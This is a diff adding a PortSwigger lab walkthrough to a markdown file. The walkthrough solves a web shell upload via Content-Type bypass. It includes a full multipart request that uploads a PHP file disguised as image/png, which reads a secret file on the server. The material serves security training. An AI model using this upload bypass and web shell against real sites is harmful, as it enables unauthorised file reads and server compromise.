@@ -17,3 +17,43 @@
     6. Read secret and submit.
 
 </details>
+
+<details>
+<summary>
+
+### Apprentice [lab](https://portswigger.net/web-security/file-upload/lab-file-upload-web-shell-upload-via-content-type-restriction-bypass):<br>Web shell upload via Content-Type restriction bypass
+
+</summary>
+
+*** This lab contains a vulnerable image upload function. It attempts to prevent users from uploading unexpected file types, but relies on checking user-controllable input to verify this.<br>To solve the lab, upload a basic PHP web shell and use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner.<br>You can log in to your own account using the following credentials: `wiener:peter`<br>***
+
+- Solution
+
+    1. Log in as `wiener:peter`.
+    2. Upload a sample image. (1px ideally).
+    3. Locate the file that has been uploaded. (i.e. files/avatars/image.png)
+    4. Analyse the POST request made and the GET request of the image.
+    5. **`D`**uplicate the `POST /my-account/avatar` request.
+    6. On a duplicated POST request press `ea` to open and edit the request body.
+    7. Edit the binary file
+        ```
+        -----------------------------110021003736074269862781810296
+        Content-Disposition: form-data; name="avatar"; filename="exploit.php"
+        Content-Type: image/png
+
+        <?php echo file_get_contents('/home/carlos/secret'); ?>
+        -----------------------------110021003736074269862781810296
+        Content-Disposition: form-data; name="user"
+
+        wiener
+        -----------------------------110021003736074269862781810296
+        Content-Disposition: form-data; name="csrf"
+
+        XdvzQpIziILt34TaP4GY1nLyFeFXhMhR
+        -----------------------------110021003736074269862781810296--
+        ```
+    8. Visit `/files/avatars/exploit.php`.
+
+
+
+</details>
